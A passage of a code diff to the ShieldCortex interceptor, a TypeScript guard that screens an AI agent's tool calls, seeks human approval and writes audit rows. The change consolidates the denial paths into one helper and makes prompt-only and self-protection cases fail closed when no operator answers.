         `[shieldcortex] Action Guard (shadow, enforce-when-ready): ${wouldOutcome === 'would_block' ? 'would have BLOCKED' : 'would have HELD for approval'} ` +
         `${context.toolName} [${v.signals.join(', ')}] — not enforced until this install meets its readiness conditions (\`shieldcortex guard readiness\`).`,
@@ -2735,7 +3397,7 @@ export function createInterceptor(
     // #999: a taint-minted block is scanned, so watch-only warns on it here.
     if (!actionGuardCfg.enforce && !unscannedBlock && !selfProtected) {
       log.warn(`[shieldcortex] ⚠️ Action Guard: ${context.toolName} — ${v.reason}`);
-      emitAudit({ ...base, action: 'warn', outcome: 'warned' }, call);
+      emitAudit({ ...base, action: 'warn', outcome: 'warned' }, rowCall);
       return;
     }
 
@@ -2743,29 +3405,44 @@ export function createInterceptor(
     // Sits between the guard's verdict and the human, and can only move the
     // answer toward caution. Off by default; when off, `brokered` is null and
     // everything below is the pre-#143 code path unchanged.
-    const brokered = await runBroker(context, v);
-    // Every downstream audit row for a brokered call carries the broker's own
-    // record alongside the guard's, so one row answers "was a model consulted,
-    // what did it say, and what did that change?".
-    const auditBase = brokered ? { ...base, broker: brokered.audit } : base;
+    // #1273: on the unattended self-protection floor the broker can choose a
+    // more specific refusal (harden) and enrich the row, but not whether the
+    // call is refused, so a broker failure there (or its own warning) means
+    // no broker decision. Every other path awaits it exactly as before.
+    const brokered = await (unattendedFloor ? runBroker(context, v).catch(() => null) : runBroker(context, v));
 
     if (brokered?.outcome === 'harden') {
       // The judge found something the rules did not. Deny outright rather than
       // offer the operator a button to be socially-engineered into tapping.
-      emitAudit({ ...auditBase, action: 'require_approval', outcome: 'auto_denied' }, call);
-      log.warn(`[shieldcortex] approval broker HARDENED ${context.toolName} to a denial: ${brokered.reason}`);
-      throw new Error(`ShieldCortex: tool call blocked — ${brokered.reason}`);
+      // #1273: the broker's audit record is read inside the row, so a record
+      // that cannot be read costs the row, not the denial.
+      denyWithAudit({
+        call: rowCall, label: 'approval broker harden',
+        row: () => ({ ...baseOf(), broker: brokered.audit, action: 'require_approval', outcome: 'auto_denied' }),
+        after: () => log.warn(`[shieldcortex] approval broker HARDENED ${context.toolName} to a denial: ${brokered.reason}`),
+        denial: () => `ShieldCortex: tool call blocked — ${brokered.reason}`,
+      });
     }
+
+    // Every downstream audit row for a brokered call carries the broker's own
+    // record alongside the guard's, so one row answers "was a model consulted,
+    // what did it say, and what did that change?".
+    // #1273: on the unattended self-protection floor it is built only inside
+    // the unattended denial's row (`auditBaseOf`); everywhere else, here.
+    const auditBaseOf = () => (brokered ? { ...baseOf(), broker: brokered.audit } : baseOf());
+    let auditBase!: ReturnType<typeof auditBaseOf>;
+    if (!unattendedFloor) auditBase = auditBaseOf();
 
     // #999: a taint-minted block is never pre-cleared, as before it stopped
     // counting as unscanned. (The shipped broker core already refuses any
     // `block`; this keeps the enforce posture from depending on that.)
-    if (brokered?.outcome === 'pre_clear' && !unscannedBlock && !selfProtected && !taintMintedBlock) {
+    // #1005: nor a prompt-only verdict; it goes to the approver as a hold.
+    if (brokered?.outcome === 'pre_clear' && !unscannedBlock && !selfProtected && !humanOnly && !taintMintedBlock) {
       // Reversible, on-host, in-context, judge-confident: proceed without
       // waiting. Loud on purpose — a release nobody approved must never be a
       // silent one, because the audit row is the only thing that will ever tell
       // the operator it happened.
-      emitAudit({ ...auditBase, action: 'require_approval', outcome: 'approved' }, call);
+      emitAudit({ ...auditBase, action: 'require_approval', outcome: 'approved' }, rowCall);
       log.warn(`[shieldcortex] approval broker PRE-CLEARED ${context.toolName} without waiting for the operator: ${brokered.reason} [${v.signals.join(', ')}]`);
       return;
     }
@@ -2781,25 +3458,43 @@ export function createInterceptor(
       // for a pre-cleared call, which already returned above. So a brokered call
       // that reaches here denies even where failurePolicy would have allowed.
       const failAction = config.failurePolicy[severity];
-      const brokerDenies = brokered ? broker!.timeoutOutcome(brokered) === 'deny' : false;
-      const deny = failAction === 'deny' || brokerDenies || selfProtected;
-      emitAudit({ ...auditBase, action: 'require_approval', outcome: deny ? 'failure_denied' : 'failure_allowed' }, call);
+      // #1273: a configured deny or the self-protection floor is enough on its
+      // own, so the broker's timeout rule is asked only when neither applies.
+      // #1005: a prompt-only verdict whose pre-clear was skipped counts as a
+      // hold here, so the broker still denies it as it denies any hold.
+      const deny = failAction === 'deny' || selfProtected
+        || (brokered ? (humanOnly || broker!.timeoutOutcome(brokered) === 'deny') : false);
       // #509: no approver means the decision was put to no human — for
-      // approval reachability, a request that did NOT reach one.
-      const unattendedAttempt = newReachAttempt();
-      if (unattendedAttempt) {
-        recordReach({ attemptId: unattendedAttempt, phase: 'resolved', answer: 'no_surface', reason: 'no approver on this session (unattended)' });
-      }
+      // approval reachability, a request that did NOT reach one. Written
+      // after the row on both branches, as before.
+      const recordUnattendedReach = (): void => {
+        const unattendedAttempt = newReachAttempt();
+        if (unattendedAttempt) {
+          recordReach({ attemptId: unattendedAttempt, phase: 'resolved', answer: 'no_surface', reason: 'no approver on this session (unattended)' });
+        }
+      };
       if (deny) {
-        log.warn(`[shieldcortex] action-guard DENIED (unattended, no approver) ${context.toolName}: ${v.reason} [${v.signals.join(", ")}]`);
-        throw new Error(`ShieldCortex: tool call blocked — ${v.reason} (no approver, failure policy: deny)`);
+        denyWithAudit({
+          call: rowCall, label: 'unattended approval',
+          row: () => ({ ...(unattendedFloor ? auditBaseOf() : auditBase), action: 'require_approval', outcome: 'failure_denied' }),
+          after: () => {
+            recordUnattendedReach();
+            log.warn(`[shieldcortex] action-guard DENIED (unattended, no approver) ${context.toolName}: ${v.reason} [${v.signals.join(", ")}]`);
+          },
+          denial: () => `ShieldCortex: tool call blocked — ${v.reason} (no approver, failure policy: deny)`,
+        });
       }
+      emitAudit({ ...auditBase, action: 'require_approval', outcome: 'failure_allowed' }, rowCall);
+      recordUnattendedReach();
       return;
     }
 
     if (!rateLimiter.shouldAllow()) {
-      emitAudit({ ...auditBase, action: 'rate_limit', outcome: 'auto_denied' }, call);
-      throw new Error('ShieldCortex: tool call auto-denied (approval rate limit exceeded)');
+      denyWithAudit({
+        call: rowCall, label: 'approval rate limit',
+        row: () => ({ ...auditBase, action: 'rate_limit', outcome: 'auto_denied' }),
+        denial: () => 'ShieldCortex: tool call auto-denied (approval rate limit exceeded)',
+      });
     }
 
     // #509 approval reach: one delivered attempt, one correlation id. An
@@ -2827,7 +3522,7 @@ export function createInterceptor(
       if (isTypedApprovalRequest(err)) {
         // #372: still no row for the hold — but the card leaves carrying the
         // closure that writes one the moment the operator answers.
-        attachDecisionAudit(err, auditBase, call);
+        attachDecisionAudit(err, auditBase, rowCall);
         if (reachAttempt) {
           // #509: the card IS the OpenClaw approval channel. Its request row
           // now; its answer — bound to THIS attempt — when the host reports
@@ -2845,32 +3540,57 @@ export function createInterceptor(
         throw err;
       }
       if (reachAttempt) {
-        const timedOut = err instanceof ApprovalTimeout;
+        const timedOut = isApprovalTimeout(err);
         recordReach(timedOut
           ? { attemptId: reachAttempt, phase: 'request', channel: 'openclaw-approver' }
           : { attemptId: reachAttempt, phase: 'resolved', answer: 'unreached', reason: 'the approver failed before a human answered' });
         if (timedOut) recordReach({ attemptId: reachAttempt, phase: 'answer', answer: 'timeout', channel: 'openclaw-approver' });
       }
-      if (brokered && err instanceof ApprovalTimeout) {
+      if (brokered && isApprovalTimeout(err)) {
         // The asymmetric path. Silence is only ever a yes for something the
         // broker already pre-cleared — and that returned long before here — so
         // in practice this is always a deny. It reads the broker's own derived
         // flag rather than re-deriving its own idea of what is safe.
-        const outcome = selfProtected ? 'deny' : broker!.timeoutOutcome(brokered);
-        emitAudit({ ...auditBase, action: 'require_approval', outcome: outcome === 'approve' ? 'approved' : 'auto_denied' }, call);
-        if (outcome === 'approve') {
-          log.warn(`[shieldcortex] approval broker: no answer in ${err.timeoutMs}ms — auto-approving pre-cleared ${context.toolName}`);
-          return;
+        // #1005: a prompt-only verdict is never approved by silence either.
+        const outcome = selfProtected || humanOnly ? 'deny' : broker!.timeoutOutcome(brokered);
+        const timeoutMs = err.timeoutMs;
+        if (outcome !== 'approve') {
+          denyWithAudit({
+            call: rowCall, label: 'brokered approval timeout',
+            row: () => ({ ...auditBase, action: 'require_approval', outcome: 'auto_denied' }),
+            after: () => log.warn(`[shieldcortex] approval broker: no answer in ${timeoutMs}ms — DENYING ${context.toolName} (fail-closed)`),
+            denial: () => `ShieldCortex: tool call blocked — no answer from the operator within ${timeoutMs}ms (fail-closed)`,
+          });
         }
-        log.warn(`[shieldcortex] approval broker: no answer in ${err.timeoutMs}ms — DENYING ${context.toolName} (fail-closed)`);
-        throw new Error(`ShieldCortex: tool call blocked — no answer from the operator within ${err.timeoutMs}ms (fail-closed)`);
+        emitAudit({ ...auditBase, action: 'require_approval', outcome: 'approved' }, rowCall);
+        log.warn(`[shieldcortex] approval broker: no answer in ${timeoutMs}ms — auto-approving pre-cleared ${context.toolName}`);
+        return;
       }
-      const failAction: FailureAction = selfProtected ? 'deny' : config.failurePolicy[severity];
-      log.warn(`[shieldcortex] ⚠️ requireApproval error: ${err instanceof Error ? err.message : err} — failure policy: ${failAction}${selfProtected ? ' (self-protection floor)' : ''}`);
-      emitAudit({ ...auditBase, action: 'require_approval', outcome: failAction === 'deny' ? 'failure_denied' : 'failure_allowed' }, call);
+      // #1271: with the broker on, a human-only card (prompt-only or a
+      // read-origin credential read) is released only by a human answer — an
+      // approver error is no answer, so it denies exactly like the brokered
+      // timeout above. Without a broker (`brokered` null) the failure policy
+      // keeps its documented meaning.
+      const humanOnlyFloor = !!brokered && humanOnly;
+      const failAction: FailureAction = selfProtected || humanOnlyFloor ? 'deny' : config.failurePolicy[severity];
+      const floor = selfProtected ? ' (self-protection floor)' : humanOnlyFloor ? ' (human-only floor: broker on, no human answer)' : '';
+      try {
+        const detail = err instanceof Error ? err.message : typeof err === 'string' ? err : 'unprintable';
+        log.warn(`[shieldcortex] ⚠️ requireApproval error: ${detail} — failure policy: ${failAction}${floor}`);
+      } catch { /* denial still applies */ }
+      // A throwing audit binding (directory create, sequence file) must not
+      // replace this denial. The host blocks only on a ShieldCortex error;
+      // any other throw is logged and the tool call is allowed.
       if (failAction === 'deny') {
-        throw new Error('ShieldCortex: tool call blocked — approval error, failure policy: deny');
+        denyWithAudit({
+          call: rowCall, label: 'requireApproval error',
+          row: () => ({ ...auditBase, action: 'require_approval', outcome: 'failure_denied' }),
+          denial: () => 'ShieldCortex: tool call blocked — approval error, failure policy: deny',
+        });
       }
+      // #1272: this allow branch already swallowed a failed audit write (with
+      // the same warning) when it merged; kept as it was.
+      emitAuditGuarded(() => ({ ...auditBase, action: 'require_approval', outcome: 'failure_allowed' }), rowCall, 'requireApproval error', failAction);
       return;
     }
 
@@ -2878,11 +3598,14 @@ export function createInterceptor(
     // inside the turn is not the OpenClaw approval channel, so its answer is
     // no reach evidence either way; only its failures above count, against.
     if (approved) {
-      emitAudit({ ...auditBase, action: 'require_approval', outcome: 'approved' }, call);
+      emitAudit({ ...auditBase, action: 'require_approval', outcome: 'approved' }, rowCall);
       return;
     }
-    emitAudit({ ...auditBase, action: 'require_approval', outcome: 'denied' }, call);
-    throw new Error('ShieldCortex: tool call denied by user');
+    denyWithAudit({
+      call: rowCall, label: 'approval denial',
+      row: () => ({ ...auditBase, action: 'require_approval', outcome: 'denied' }),
+      denial: () => 'ShieldCortex: tool call denied by user',
+    });
   }
 
   async function handleToolCall(context: ToolCallContext): Promise<void> {
@@ -2916,17 +3639,19 @@ export function createInterceptor(
     // X-Ray content scan — fast, synchronous, no I/O
     const xrayResult = xrayMemoryGuard(content, title || undefined);
     if (!xrayResult.allowed) {
-      const xrayEntry: InterceptAuditEntry = {
-        type: 'intercept', tool: context.toolName, severity: 'critical',
-        firewallResult: 'BLOCK', threats: xrayResult.findings.map(f => f.category),
-        anomalyScore: 1,
-        // X-Ray short-circuits before the pipeline runs — no pipeline result.
-        trustScore: 0, sensitivityLevel: 'INTERNAL', fragmentationScore: null, pipelineDurationMs: 0,
-        action: 'auto_deny', outcome: 'auto_denied',
-        preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-      };
-      emitAudit(xrayEntry, call);
-      throw new Error(`ShieldCortex: tool call blocked by X-Ray memory guard (risk: ${xrayResult.riskLevel}, findings: ${xrayResult.findings.length})`);
+      denyWithAudit({
+        call, label: 'X-Ray memory guard',
+        row: () => ({
+          type: 'intercept', tool: context.toolName, severity: 'critical',
+          firewallResult: 'BLOCK', threats: xrayResult.findings.map(f => f.category),
+          anomalyScore: 1,
+          // X-Ray short-circuits before the pipeline runs — no pipeline result.
+          trustScore: 0, sensitivityLevel: 'INTERNAL', fragmentationScore: null, pipelineDurationMs: 0,
+          action: 'auto_deny', outcome: 'auto_denied',
+          preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
+        }),
+        denial: () => `ShieldCortex: tool call blocked by X-Ray memory guard (risk: ${xrayResult.riskLevel}, findings: ${xrayResult.findings.length})`,
+      });
     }
 
     let severity: Severity;
@@ -2953,32 +3678,41 @@ export function createInterceptor(
       sensitivityLevel = result.sensitivity.level;
       fragmentationScore = result.fragmentation?.score ?? null;
     } catch (err) {
-      log.warn(`[shieldcortex] ⚠️ Defence pipeline error: ${err instanceof Error ? err.message : err}`);
       const failAction = config.failurePolicy.high;
-      const entry: InterceptAuditEntry = {
+      // #1273: thrownText, so a Symbol from the pipeline cannot make the line throw.
+      const warnPipelineError = (): void => log.warn(`[shieldcortex] ⚠️ Defence pipeline error: ${thrownText(err)}`);
+      const pipelineErrorEntry = (outcome: 'failure_denied' | 'failure_allowed'): InterceptAuditEntry => ({
         type: 'intercept', tool: context.toolName, severity: 'high',
         firewallResult: 'ERROR', threats: ['pipeline_error'], anomalyScore: 0,
         // Pipeline threw — no result in scope, use documented defaults.
         trustScore: 0, sensitivityLevel: 'INTERNAL', fragmentationScore: null, pipelineDurationMs: 0,
-        action: 'require_approval', outcome: failAction === 'deny' ? 'failure_denied' : 'failure_allowed',
+        action: 'require_approval', outcome,
         preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-      };
-      emitAudit(entry, call);
+      });
       if (failAction === 'deny') {
-        throw new Error('ShieldCortex: tool call blocked — pipeline error, failure policy: deny');
+        denyWithAudit({
+          call, label: 'defence pipeline error',
+          before: warnPipelineError,
+          row: () => pipelineErrorEntry('failure_denied'),
+          denial: () => 'ShieldCortex: tool call blocked — pipeline error, failure policy: deny',
+        });
       }
+      warnPipelineError();
+      emitAudit(pipelineErrorEntry('failure_allowed'), call);
       return;
     }
 
     if (denyCache.isDenied(context.toolName, fullContent)) {
-      const entry: InterceptAuditEntry = {
-        type: 'intercept', tool: context.toolName, severity, firewallResult,
-        threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
-        action: 'auto_deny', outcome: 'auto_denied',
-        preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-      };
-      emitAudit(entry, call);
-      throw new Error('ShieldCortex: tool call auto-denied (previously denied content)');
+      denyWithAudit({
+        call, label: 'previously denied content',
+        row: () => ({
+          type: 'intercept', tool: context.toolName, severity, firewallResult,
+          threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
+          action: 'auto_deny', outcome: 'auto_denied',
+          preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
+        }),
+        denial: () => 'ShieldCortex: tool call auto-denied (previously denied content)',
+      });
     }
 
     const action = config.severityActions[severity];
@@ -3010,32 +3744,40 @@ export function createInterceptor(
     if (typeof context.requireApproval !== 'function') {
       // requireApproval unavailable (pre-v2026.3.28) — apply failurePolicy, not blanket allow
       const failAction = config.failurePolicy[severity];
-      log.warn(`[shieldcortex] ⚠️ requireApproval not available for ${severity} risk in ${context.toolName} — failure policy: ${failAction}`);
-      const entry: InterceptAuditEntry = {
+      const warnUnavailable = (): void => log.warn(`[shieldcortex] ⚠️ requireApproval not available for ${severity} risk in ${context.toolName} — failure policy: ${failAction}`);
+      const unavailableEntry = (outcome: 'failure_denied' | 'failure_allowed'): InterceptAuditEntry => ({
         type: 'intercept', tool: context.toolName, severity, firewallResult,
         threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
         action: 'require_approval',
-        outcome: failAction === 'deny' ? 'failure_denied' : 'failure_allowed',
+        outcome,
         preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-      };
-      emitAudit(entry, call);
+      });
       if (failAction === 'deny') {
-        throw new Error(`ShieldCortex: tool call blocked — requireApproval unavailable, failure policy: deny`);
+        denyWithAudit({
+          call, label: 'requireApproval unavailable',
+          before: warnUnavailable,
+          row: () => unavailableEntry('failure_denied'),
+          denial: () => 'ShieldCortex: tool call blocked — requireApproval unavailable, failure policy: deny',
+        });
       }
+      warnUnavailable();
+      emitAudit(unavailableEntry('failure_allowed'), call);
       return;
     }
 
     if (!rateLimiter.shouldAllow()) {
-      log.warn('[shieldcortex] ⚠️ Too many approval prompts — auto-denying');
-      const entry: InterceptAuditEntry = {
-        type: 'intercept', tool: context.toolName, severity, firewallResult,
-        threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
-        action: 'rate_limit', outcome: 'auto_denied',
-        preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-      };
-      emitAudit(entry, call);
-      denyCache.addDenial(context.toolName, fullContent);
-      throw new Error('ShieldCortex: tool call auto-denied (rate limit exceeded)');
+      denyWithAudit({
+        call, label: 'approval rate limit',
+        before: () => log.warn('[shieldcortex] ⚠️ Too many approval prompts — auto-denying'),
+        row: () => ({
+          type: 'intercept', tool: context.toolName, severity, firewallResult,
+          threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
+          action: 'rate_limit', outcome: 'auto_denied',
+          preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
+        }),
+        after: () => denyCache.addDenial(context.toolName, fullContent),
+        denial: () => 'ShieldCortex: tool call auto-denied (rate limit exceeded)',
+      });
     }
 
     const message = formatApprovalPrompt({ tool: context.toolName, severity, firewallResult, threats, content: fullContent });
@@ -3058,18 +3800,25 @@ export function createInterceptor(
         throw err;
       }
       const failAction = config.failurePolicy[severity];
-      log.warn(`[shieldcortex] ⚠️ requireApproval error: ${err instanceof Error ? err.message : err} — failure policy: ${failAction}`);
-      const entry: InterceptAuditEntry = {
+      // #1273: thrownText, so a Symbol from the approver cannot make the line throw.
+      const warnApproverError = (): void => log.warn(`[shieldcortex] ⚠️ requireApproval error: ${thrownText(err)} — failure policy: ${failAction}`);
+      const approverErrorEntry = (outcome: 'failure_denied' | 'failure_allowed'): InterceptAuditEntry => ({
         type: 'intercept', tool: context.toolName, severity, firewallResult,
         threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
         action: 'require_approval',
-        outcome: failAction === 'deny' ? 'failure_denied' : 'failure_allowed',
+        outcome,
         preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-      };
-      emitAudit(entry, call);
+      });
       if (failAction === 'deny') {
-        throw new Error(`ShieldCortex: tool call blocked — requireApproval error, failure policy: deny`);
+        denyWithAudit({
+          call, label: 'requireApproval error',
+          before: warnApproverError,
+          row: () => approverErrorEntry('failure_denied'),
+          denial: () => 'ShieldCortex: tool call blocked — requireApproval error, failure policy: deny',
+        });
       }
+      warnApproverError();
+      emitAudit(approverErrorEntry('failure_allowed'), call);
       return;
     }
 
@@ -3085,15 +3834,17 @@ export function createInterceptor(
     }
 
     // Denied
-    denyCache.addDenial(context.toolName, fullContent);
-    const entry: InterceptAuditEntry = {
-      type: 'intercept', tool: context.toolName, severity, firewallResult,
-      threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
-      action: 'require_approval', outcome: 'denied',
-      preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
-    };
-    emitAudit(entry, call);
-    throw new Error('ShieldCortex: tool call denied by user');
+    denyWithAudit({
+      call, label: 'approval denial',
+      before: () => denyCache.addDenial(context.toolName, fullContent),
+      row: () => ({
+        type: 'intercept', tool: context.toolName, severity, firewallResult,
+        threats, anomalyScore, trustScore, sensitivityLevel, fragmentationScore, pipelineDurationMs,
+        action: 'require_approval', outcome: 'denied',
+        preview: fullContent.slice(0, 200), ts: new Date().toISOString(),
+      }),
+      denial: () => 'ShieldCortex: tool call denied by user',
+    });
   }
 
   function resetSession(): void {
